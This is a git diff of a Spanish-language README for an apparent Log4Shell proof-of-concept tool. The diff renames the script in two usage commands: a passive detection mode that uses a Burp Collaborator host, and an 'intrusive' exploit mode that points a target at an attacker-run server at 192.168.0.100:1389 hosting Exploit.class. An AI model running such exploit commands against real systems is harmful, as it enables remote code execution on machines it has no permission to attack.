@@ -38,12 +38,12 @@ mvn clean package -DskipTests
 ## Uso
 ### Modo detección pasiva:
 ```bash
-python3 log4shell_poc.py -u http://target.com -i burp.collab.net -m detect
+python3 main.py -u http://target.com -i burp.collab.net -m detect
 ```
 
 ### Modo intrusivo (requiere Exploit.class en tu HTTP):
 ```bash
-python3 log4shell_poc.py -u http://target.com -i 192.168.0.100:1389 -m exploit
+python3 main.py -u http://target.com -i 192.168.0.100:1389 -m exploit
 ```
 ---
 
